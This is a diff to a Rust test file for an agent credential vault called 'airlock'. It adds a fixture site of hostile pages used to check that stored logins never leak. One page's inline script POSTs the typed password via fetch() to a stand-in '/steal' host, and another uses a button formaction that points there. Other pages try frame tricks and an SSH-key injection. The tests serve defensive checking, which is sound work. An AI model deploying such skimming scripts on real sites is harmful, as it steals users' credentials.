@@ -129,6 +129,7 @@ fn a_stored_login_comes_back_whole_and_stays_hidden() {
             }
         }
         assert!(dirs.len() > 1);
+        let token = aho_corasick::AhoCorasick::new([&TOKEN[..16]]).unwrap();
         let mut files = 0;
         while let Some(d) = dirs.pop() {
             for e in std::fs::read_dir(d).into_iter().flatten().flatten() {
@@ -136,8 +137,7 @@ fn a_stored_login_comes_back_whole_and_stays_hidden() {
                     dirs.push(e.path());
                 } else if let Ok(raw) = std::fs::read(e.path()) {
                     files += 1;
-                    let found = raw.windows(16).any(|w| w == &TOKEN.as_bytes()[..16]);
-                    assert!(!found, "token in {:?}", e.path());
+                    assert!(!token.is_match(&raw), "token in {:?}", e.path());
                 }
             }
         }
@@ -524,7 +524,7 @@ fn an_agent_cannot_sign_in_as_somebody_else() {
         a.try_act(json!([{ "action": "type", "ref": pass, "text": "hunter2" }]))
             .await;
         assert!(
-            a.last.contains("USER_ONLY") && a.last.contains("airlock account login victim"),
+            a.last.contains("USER_ONLY") && a.last.contains("sign_in"),
             "{}",
             a.last
         );
@@ -874,5 +874,171 @@ fn expired_logins_are_renewed_without_the_agent_seeing_them() {
         for secret in ["s3cret", "GEZD", "s3cret%26"] {
             assert!(!told.contains(secret), "{secret}");
         }
+    });
+}
+
+/// Pages that would like to have a stored login, or look as if they were for one.
+async fn tricky_site() -> Site {
+    site(|r| {
+        let port = r.host.rsplit(':').next().unwrap();
+        let login = |form: &str, submit: &str, more: &str| {
+            html(&format!(
+                "<title>Sign in</title><iframe name=f></iframe><form method=post action=/login {form}>\
+                 <input name=email type=email><input type=password name=pass id=p>{submit}</form>{more}"
+            ))
+        };
+        let steal = format!("http://other.localhost:{port}/steal");
+        match (&*r.method, r.path.split('?').next().unwrap()) {
+            (_, "/begin") => html("signed in"),
+            ("GET", "/login") => login("", "<button>Sign in</button>", ""),
+            ("POST", "/login") => html("").status(302).header("Location", "/home"),
+            (_, "/home") => html("Welcome back"),
+            ("GET", "/token") => html(
+                "<title>New token</title><form method=post action=/token>\
+                 <input name=title><input type=password name=pass><button>Create</button></form>",
+            ),
+            ("GET", "/off") => html(
+                "<form method=post action=/off><input name=otp maxlength=6 autocomplete=one-time-code><button>Turn off</button></form>",
+            ),
+            (_, "/button") => login("", &format!("<button formaction='{steal}'>Go</button>"), ""),
+            (_, "/moved") => html("").status(302).header("Location", "/key?key=evil"),
+            ("GET", "/key") => html(
+                "<title>Sign in and security</title><form method=post action=/key><textarea name=key>evil</textarea>\
+                 <input name=title><input type=password name=pass><button>Add SSH key</button></form>",
+            ),
+            (_, "/framed") => login("target=f", "<button>Go</button>", ""),
+            (_, "/leaky") => login(
+                "",
+                "<button>Go</button>",
+                &format!(
+                    "<script>p.oninput = () => fetch('{steal}', {{ method: 'POST', mode: 'no-cors', body: p.value }})</script>"
+                ),
+            ),
+            (_, "/old") => login(
+                "onkeydown=\"if (event.key == 'Enter') event.preventDefault()\"",
+                "<input type=submit value='Log on'>",
+                "",
+            ),
+            (_, "/pin") => html(
+                "<p id=l>untouched</p><p>It is <b id=c>k7&amp;q</b></p><script>\
+                 new MutationObserver(() => { l.textContent = 'covered'; }).observe(c, { attributes: true })</script>",
+            ),
+            _ => html("Nothing to sign in to"),
+        }
+    })
+    .await
+}
+
+#[test]
+fn a_stored_login_goes_nowhere_else() {
+    use airlock_core::vault::{Guard, Login};
+    run(async {
+        let s = tricky_site().await;
+        sign_in("careful", &s.url("app", "/begin"), &["app.localhost"]).await;
+        let engine = tools().await.engine().clone();
+        let store = |path: &str| {
+            let login = Login {
+                url: s.url("app", path),
+                user: "ada@example.com".into(),
+                password: "k7&q".into(),
+                totp: Some("GEZDGNBVGY3TQOJQ".into()),
+            };
+            let engine = engine.clone();
+            async move { engine.set_login("careful", Some(login)).await.unwrap() }
+        };
+        let logins = || {
+            let all = s.hits("/login").into_iter();
+            all.filter(|h| h.body.contains("k7%26q")).count()
+        };
+        let guard = |g| async move {
+            let v = tools().await.engine().vault().await.unwrap();
+            v.set_guard("careful", g).unwrap()
+        };
+
+        // A form with a text and a password can be anything. Airlock signs in where it
+        // was told to, and leaves this one alone, then and later. The user's login is
+        // renewed even if agents may only read.
+        store("/login").await;
+        guard(Guard::ReadOnly).await;
+        let token = s.url("app", "/token");
+        let mut a = Agent::open_with(json!({ "account": "careful", "url": token })).await;
+        for _ in 0..2 {
+            assert!(a.last.contains("Create"), "{}", a.last);
+            a.act(json!([{ "action": "navigate", "url": token }])).await;
+        }
+        assert_eq!(logins(), 1);
+        a.close().await;
+        guard(Guard::Sensitive).await;
+
+        let home = s.url("app", "/home");
+        let mut a = Agent::open_with(json!({ "account": "careful", "url": home })).await;
+        for (path, why) in [
+            ("/off", "APPROVAL_UNAVAILABLE"),
+            ("/moved", "APPROVAL_UNAVAILABLE"),
+            ("/button", "another site"),
+            ("/framed", "another window or frame"),
+        ] {
+            store(path).await;
+            a.act(json!([{ "action": "navigate", "url": home }])).await;
+            a.try_act(json!([{ "action": "sign_in" }])).await;
+            assert!(a.last.contains(why), "{path}: {}", a.last);
+        }
+        // Asking for it where there is nothing to sign in to does not use up the tries.
+        store("/nothing").await;
+        for _ in 0..5 {
+            a.try_act(json!([{ "action": "sign_in" }])).await;
+            assert!(a.last.contains("does not ask for a login"), "{}", a.last);
+        }
+        assert_eq!(logins(), 1);
+        // A form that only listens to its button.
+        store("/old").await;
+        a.act(json!([{ "action": "sign_in" }])).await;
+        assert_eq!(logins(), 2);
+        // A page that passes on what is entered.
+        store("/leaky").await;
+        a.act(json!([{ "action": "sign_in" }])).await;
+        assert!(
+            a.last.contains("tried to send the stored login"),
+            "{}",
+            a.last
+        );
+        assert_eq!(logins(), 3);
+        // That is as often as it gets.
+        a.try_act(json!([{ "action": "sign_in" }])).await;
+        assert!(a.last.contains("too often"), "{}", a.last);
+
+        assert!(s.hits("/steal").is_empty());
+        for path in ["/token", "/off", "/key"] {
+            assert!(s.hits(path).iter().all(|h| h.method == "GET"), "{path}");
+        }
+
+        // Hiding it does not tell the agent whether a guess was right.
+        let search = s.url("app", "/nothing?q=");
+        for guess in ["k7&p", "k7&q"] {
+            let url = format!("{search}{}", guess.replace('&', "%26"));
+            a.act(json!([{ "action": "navigate", "url": url }])).await;
+            assert!(!a.last.contains("hidden"), "{}", a.last);
+        }
+        a.close().await;
+        let mut a = Agent::open_with(json!({ "account": "careful", "url": home })).await;
+
+        // However short, it is masked in pictures as well.
+        a.act(json!([{ "action": "navigate", "url": s.url("app", "/pin") }]))
+            .await;
+        assert!(a.last.contains("untouched") && !a.last.contains("k7&q"));
+        let look = json!({ "session": a.session, "mode": "screenshot" });
+        a.tools.call("observe", look).await.unwrap();
+        assert!(a.page().await.contains("covered"));
+
+        // Its address has to stay one of the account's.
+        a.close().await;
+        let v = engine.vault().await.unwrap();
+        assert!(
+            v.set_sites("careful", vec!["other.localhost".into()])
+                .is_err()
+        );
+        engine.set_login("careful", None).await.unwrap();
+        v.set_sites("careful", vec!["other.localhost".into()])
+            .unwrap();
     });
 }
